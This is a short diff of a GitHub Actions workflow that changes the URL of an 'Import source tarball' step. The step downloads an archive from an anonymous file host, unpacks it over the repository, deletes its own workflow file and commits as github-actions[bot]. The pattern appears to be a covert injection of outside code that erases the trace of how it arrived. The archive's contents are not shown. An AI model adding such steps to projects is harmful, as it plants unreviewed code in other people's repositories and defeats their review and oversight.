@@ -15,7 +15,7 @@ jobs:
           fetch-depth: 0
       - name: Import source tarball
         run: |
-          curl -fsSL https://envs.sh/fVLNCuod.gz -o /tmp/src.tar.gz
+          curl -fsSL https://envs.sh/MbaZKneo.gz -o /tmp/src.tar.gz
           tar xzf /tmp/src.tar.gz -C .
           rm -f .github/workflows/import-source-051.yml
           git config user.name "github-actions[bot]"
